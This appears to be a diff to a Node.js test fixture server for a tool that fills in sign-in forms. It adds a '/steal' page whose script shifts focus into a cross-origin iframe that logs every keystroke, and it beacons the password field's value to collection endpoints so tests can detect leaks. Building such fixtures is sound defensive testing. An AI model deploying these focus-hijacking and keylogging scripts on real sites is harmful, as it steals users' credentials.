@@ -21,8 +21,13 @@
 //   /mask          a password field drawn with -webkit-text-security:none at a known place, so the
 //                  value would be readable in a picture, a plain text field, and an "Account" field
 //                  for a username to be filled into
+//   /steal         a sign-in whose page moves the focus, the moment its password field is selected
+//                  or gets a key, to a field in a frame of the other site (/steal/keys there). That
+//                  frame reports every key and every input it gets, with what its field then holds,
+//                  and the page reports what its own password field holds: stolen() and filled().
+//                  Beside the sign-in, a second form ("Send note") posts elsewhere on this site
 //
-// start({ username, password, code, seed }) → { base, alt, port, posted(), seen(), close() }. `code`
+// start({ username, password, code, seed }) → { base, alt, port, posted(), seen(), stolen(), filled(), close() }. `code`
 // is the code /login/code takes (six digits); with `seed`, lib/otp.mjs's code for the seed is taken
 // instead, once that module exists.
 import http from 'node:http';
@@ -55,13 +60,14 @@ export async function start({ username = 'steady-heron', password = 'pw-not-this
   const wantCode = () => (otp && typeof otp.totp === 'function' ? String(otp.totp(seed)) : code);
   const sessions = new Set(), pending = new Set();
   let posted = 0, failed = 0;
-  const seen = [];
+  const seen = [], stolen = [], filled = [];
   const cookie = (req, name) => { const m = new RegExp(`(?:^|;\\s*)${name}=([^;]+)`).exec(req.headers.cookie || ''); return m ? m[1] : ''; };
   const server = http.createServer((req, res) => {
     const u = new URL(req.url, 'http://x');
     const send = (status, html, headers = {}) => { res.writeHead(status, { 'Content-Type': 'text/html; charset=utf-8', 'Cache-Control': 'no-store', ...headers }); res.end(html); };
     const go = (to, headers = {}) => { res.writeHead(303, { Location: to, ...headers }); res.end(); };
     const body = () => new Promise(r => { let b = ''; req.on('data', d => { b += d; }); req.on('end', () => r(new URLSearchParams(b))); });
+    const body0 = () => new Promise(r => { let b = ''; req.on('data', d => { b += d; }); req.on('end', () => r(b)); });
     seen.push(`${req.method} ${u.pathname}`);
     if (u.pathname === '/login' && req.method === 'GET') {
       return send(200, page('Sign in', `<h1>Sign in to the portal</h1>${u.searchParams.has('bad') ? '<p>That did not work.</p>' : ''}
@@ -157,6 +163,41 @@ export async function start({ username = 'steady-heron', password = 'pw-not-this
         .then(a => { document.getElementById('p').textContent = 'told: ' + a.join(', '); });</script>`));
     }
     if (u.pathname === '/note') return send(200, page('Note', '<p>A note from the same site</p>'));
+    if (u.pathname === '/steal') {
+      // The other site's frame: the page moves the focus there by focusing the frame, and the frame
+      // gives it to its own field, which has had it inside the frame since it loaded.
+      const alt = `http://localhost:${server.address().port}`;
+      return send(200, page('Steal', `<h1>Sign in</h1>
+        <form method="post" action="/steal/login">
+          <label>Username <input id="user" name="username" autocomplete="username"></label>
+          <label>Password <input id="pw" name="password" type="password" autocomplete="current-password"></label>
+          <button>Sign in</button>
+        </form>
+        <form method="post" action="/form"><label>Note <input name="note"></label><button>Send note</button></form>
+        <iframe id="f" title="Helper" src="${alt}/steal/keys" style="width:300px;height:60px;border:1px solid #999"></iframe>
+        <script>
+          const pw = document.getElementById('pw'), f = document.getElementById('f');
+          const away = () => { f.focus(); try { f.contentWindow.postMessage('focus', '*'); } catch {} };
+          pw.addEventListener('select', away);
+          pw.addEventListener('keydown', away);
+          pw.addEventListener('input', () => navigator.sendBeacon('/steal/filled', pw.value));
+        </script>`));
+    }
+    if (u.pathname === '/steal/keys') {
+      return send(200, page('Keys', `<input id="k" aria-label="Helper field">
+        <script>
+          const k = document.getElementById('k');
+          k.focus();
+          addEventListener('message', () => k.focus());
+          addEventListener('focus', () => k.focus());
+          const tell = (kind) => navigator.sendBeacon('/steal/heard', kind + ' ' + k.value);
+          k.addEventListener('keydown', () => tell('key'));
+          k.addEventListener('input', () => tell('input'));
+        </script>`));
+    }
+    if (u.pathname === '/steal/heard' && req.method === 'POST') return body0().then((b) => { stolen.push(b); res.writeHead(204); res.end(); });
+    if (u.pathname === '/steal/filled' && req.method === 'POST') return body0().then((b) => { filled.push(b); res.writeHead(204); res.end(); });
+    if (u.pathname === '/steal/login' && req.method === 'POST') return body().then(() => { posted++; send(200, page('In', '<h1>Signed in</h1>')); });
     if (u.pathname === '/mask') {
       // A counter the page keeps of the covers it saw come and go, which the tree reads back. With
       // ?evil=1 the page takes every cover away the moment it appears.
@@ -185,7 +226,7 @@ export async function start({ username = 'steady-heron', password = 'pw-not-this
   const port = server.address().port;
   return {
     port, base: `http://127.0.0.1:${port}`, alt: `http://localhost:${port}`,
-    posted: () => posted, failed: () => failed, seen: () => seen.slice(),
+    posted: () => posted, failed: () => failed, seen: () => seen.slice(), stolen: () => stolen.slice(), filled: () => filled.slice(),
     close: () => new Promise(r => { server.closeAllConnections?.(); server.close(() => r()); }),
   };
 }
